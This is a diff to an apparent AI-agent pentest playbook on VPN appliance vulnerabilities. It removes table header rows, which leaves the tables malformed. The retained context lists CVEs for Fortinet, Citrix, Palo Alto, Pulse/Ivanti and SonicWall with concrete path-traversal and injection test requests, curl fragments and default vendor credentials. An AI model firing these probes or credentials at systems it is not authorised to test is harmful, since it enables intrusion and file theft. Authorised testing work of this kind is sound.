@@ -182,8 +182,6 @@ curl -sk 'https://target/+CSCOT+/translation-table?type=mst&textdomain=/%2bCSCOE
 
 ### Fortinet FortiGate / FortiOS
 
-| CVE | Affects | Type | Test |
-|---|---|---|---|
 | **CVE-2018-13379** | FortiOS 5.4-6.0 | Path traversal — sslvpn_websession file read | `GET /remote/fgt_lang?lang=/../../../..//////////dev/cmdb/sslvpn_websession` |
 | **CVE-2022-42475** | FortiOS 7.x specific | Heap overflow — pre-auth RCE | Complex exploit; test with `nuclei` template `CVE-2022-42475` |
 | **CVE-2023-27997** (XORtigate) | FortiOS various | Heap overflow — pre-auth RCE | Public PoCs exist; nuclei template available |
@@ -205,8 +203,6 @@ curl -sk --path-as-is 'https://target/remote/fgt_lang?lang=/../../../../////////
 
 ### Citrix NetScaler / ADC / Gateway
 
-| CVE | Affects | Type | Test |
-|---|---|---|---|
 | **CVE-2019-19781** (Shitrix) | ADC/Gateway 10.5-13.0 specific | Path traversal → RCE via XML upload | `GET /vpn/../vpns/cfg/smb.conf` |
 | **CVE-2022-27518** | ADC/Gateway with SAML configured | Pre-auth RCE | Complex; test with nuclei |
 | **CVE-2023-3519** | NetScaler ADC/Gateway 13.0-13.1 specific | Pre-auth RCE via crafted HTTP | Public PoCs exist |
@@ -225,8 +221,6 @@ curl -sk --path-as-is 'https://target/vpn/../vpns/cfg/smb.conf'
 
 ### Palo Alto GlobalProtect
 
-| CVE | Affects | Type | Test |
-|---|---|---|---|
 | **CVE-2024-3400** | PAN-OS 10.2-11.1 with GP enabled | Command injection — pre-auth RCE | `POST /ssl-vpn/login.esp` with crafted Cookie header containing `SESSID=../../../var/log/pan/test.txt` |
 
 ```bash
@@ -239,8 +233,6 @@ curl -sk -X POST 'https://target/ssl-vpn/login.esp' \
 
 ### Pulse Secure / Ivanti Connect Secure / Policy Secure
 
-| CVE | Affects | Type | Test |
-|---|---|---|---|
 | **CVE-2019-11510** | Pulse Connect Secure 8.x-9.x | Arbitrary file read | `GET /dana-na/../dana/html5acc/guacamole/../../../../../../../etc/passwd?/dana/html5acc/guacamole/` |
 | **CVE-2021-22893** | Pulse Connect Secure 9.x | Pre-auth RCE | Complex multi-step; test with nuclei |
 | **CVE-2024-21887** | Ivanti Connect Secure 9.1-22.6 | Command injection on web component | `POST /api/v1/totp/user-backup-code/` with crafted body |
@@ -253,8 +245,6 @@ curl -sk --path-as-is 'https://target/dana-na/../dana/html5acc/guacamole/../../.
 
 ### SonicWall
 
-| CVE | Affects | Type | Test |
-|---|---|---|---|
 | **CVE-2021-20016** | SMA 100 series specific firmware | SQL injection — pre-auth | nuclei template available |
 | **CVE-2024-40766** | SonicOS specific | Access-control flaw | Specific firmware versions |
 
@@ -286,7 +276,6 @@ Look for:
 ## Default credentials (test sparingly — lockout risk)
 
 | Vendor | User | Password | Notes |
-|---|---|---|---|
 | Cisco ASA | admin | cisco | Default factory; rarely seen in prod |
 | Cisco ASA | enable_15 | cisco | Console |
 | Fortinet | admin | (empty) | Factory default |
@@ -450,7 +439,6 @@ If a row is empty, that is the finding: write the gap in the ledger and route it
 **It does not:** escalate, chain, prove or report. Those belong to the skills below, and a confirmed result must leave this skill immediately.
 
 | If you need | Load |
-|---|---|
 | the finding is confirmed and needs to get stronger | `escalation-on-landing` |
 | the payload will not land | `exploit-completion` |
 | the same shape should be checked elsewhere | `hunt-variant` |
